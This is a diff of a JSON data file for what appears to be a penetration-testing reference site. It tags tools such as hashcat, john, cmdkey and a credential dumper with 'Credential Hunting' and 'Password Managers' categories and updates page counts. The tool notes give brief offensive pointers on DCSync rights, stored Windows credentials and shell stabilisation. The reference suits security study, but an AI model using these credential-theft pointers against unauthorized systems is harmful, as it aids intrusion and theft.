         [
          "**rpcclient**",
@@ -36084,7 +36938,7 @@
          "Kali / Linux",
          "user",
          "Checked on Samba 4.24.5. -N is an anonymous/null session, not a guest account.",
-         "SMB"
+         "SMB, Credential Hunting"
         ],
         [
          "**smbmap**",
@@ -36270,7 +37124,7 @@
          "Kali / Linux",
          "user",
          "No default timeout: add --max-time on anything that can hang. -I is HEAD and behaves differently from a GET.",
-         "Troubleshooting, Directory & Virtual Host Enumeration, OSINT & External Footprinting, Vulnerability Assessment, FTP, WinRM, Debug Ports, POP3 & IMAP, Oracle TNS, HTTP & HTTPS, SQL Injection, Cross-Site Scripting, File Inclusion, Command Injection, File Upload, IDOR, XXE, Common Web Applications, Security Filters & HTTP Verb Tampering, Login Brute Forcing, Web Proxies, Shells & File Transfer, File Transfer, Tunneling & Pivoting"
+         "Troubleshooting, Directory & Virtual Host Enumeration, OSINT & External Footprinting, Vulnerability Assessment, FTP, WinRM, Debug Ports, POP3 & IMAP, Oracle TNS, HTTP & HTTPS, SQL Injection, Cross-Site Scripting, File Inclusion, Command Injection, File Upload, IDOR, XXE, Common Web Applications, Security Filters & HTTP Verb Tampering, Login Brute Forcing, Web Proxies, Shells & File Transfer, File Transfer, Tunneling & Pivoting, Credential Hunting"
         ],
         [
          "**feroxbuster**",
@@ -36435,7 +37289,7 @@
          "Kali / Linux",
          "user (GPU drivers for GPU mode)",
          "Rule files ship in hashcat-data and the set differs by release: best64.rule is absent on the audit host while other rules are present. Check ls /usr/share/hashcat/rules before using -r.",
-         "IPMI, Active Directory, Passwords & Hashes, Cracking Protected Files & Archives"
+         "IPMI, Active Directory, Passwords & Hashes, Cracking Protected Files & Archives, Password Managers"
         ],
         [
          "**hashid**",
@@ -36471,7 +37325,7 @@
          "Kali / Linux",
          "user",
          "Needs the jumbo build for --format=NT and most hash formats; the core build supports far less.",
-         "SSH, Passwords & Hashes, Cracking Protected Files & Archives"
+         "SSH, Passwords & Hashes, Cracking Protected Files & Archives, Password Managers"
         ],
         [
          "**ProcDump**",
@@ -36516,7 +37370,7 @@
          "Windows",
          "user",
          "DPAPI decryption is tied to the user context that can read the master key.",
-         "Windows Privilege Escalation"
+         "Windows Privilege Escalation, Credential Hunting"
         ],
         [
          "**ssh2john**",
@@ -36735,7 +37589,7 @@
          "Kali / Linux",
          "user",
          "python3 -m http.server is the transfer server; the pty module gives a stable shell.",
-         "SMTP, RDP, Cross-Site Scripting, File Inclusion, Command Injection, XXE, Shells & File Transfer, File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Pass the Ticket & Pass the Certificate, Linux Privilege Escalation, Tunneling & Pivoting"
+         "SMTP, RDP, Cross-Site Scripting, File Inclusion, Command Injection, XXE, Shells & File Transfer, File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Pass the Ticket & Pass the Certificate, Linux Privilege Escalation, Tunneling & Pivoting, Credential Hunting, Password Managers"
         ],
         [
          "**rlwrap**",
@@ -36816,7 +37670,7 @@
          "Kali / Linux",
          "user",
          "Not installed on the audit host and not part of a minimal Debian install. For one known credential, not a wordlist loop.",
-         "SSH, Login Brute Forcing"
+         "SSH, Login Brute Forcing, Credential Hunting"
         ],
         [
          "**sshuttle**",
@@ -36891,7 +37745,7 @@
          "Windows",
          "user",
          "Stores credentials in the user profile; /list shows them, /delete:target removes them.",
-         "Windows Privilege Escalation"
+         "Windows Privilege Escalation, Credential Hunting"
         ],
         [
          "**EoPLoadDriver**",
@@ -36981,7 +37835,7 @@
          "Windows",
          "local administrator (SYSTEM for some modules)",
          "Almost always blocked by AV/Defender; lsadump::dcsync also needs DCSync rights or a DC.",
-         "Bleeding Edge Vulnerabilities, Pass the Ticket & Pass the Certificate, Windows Privilege Escalation, Passwords & Hashes"
+         "Bleeding Edge Vulnerabilities, Pass the Ticket & Pass the Certificate, Windows Privilege Escalation, Passwords & Hashes, Credential Hunting"
         ],
         [
          "**msiexec**",
@@ -36999,7 +37853,7 @@
          "Windows",
          "user; admin for account and group changes",
          "net user/group/localgroup are local; net rpc ... on Kali is Samba's client, a different tool with the same name.",
-         "RDP, WinRM, File Transfer, Active Directory, BloodHound, Windows Privilege Escalation"
+         "RDP, WinRM, File Transfer, Active Directory, BloodHound, Windows Privilege Escalation, Credential Hunting"
         ],
         [
          "**netsh**",
@@ -37367,6 +38221,14 @@
    "label": "Passwords & Hashes"
   },
   {
+   "id": "credhunt",
+   "label": "Credential Hunting"
+  },
+  {
+   "id": "vaults",
+   "label": "Password Vault"
+  },
+  {
    "id": "linux",
    "label": "Linux PrivEsc"
   },
@@ -37492,9 +38354,9 @@
    "icon": "🚇",
    "order": 80,
    "description": "Reuse what you find and move through the network: hashes, passwords, tunnels, port forwards and SOCKS.",
-   "pageCount": 3,
-   "stepCount": 96,
-   "commandCount": 118
+   "pageCount": 5,
+   "stepCount": 110,
+   "commandCount": 135
   },
   {
    "id": "reference",
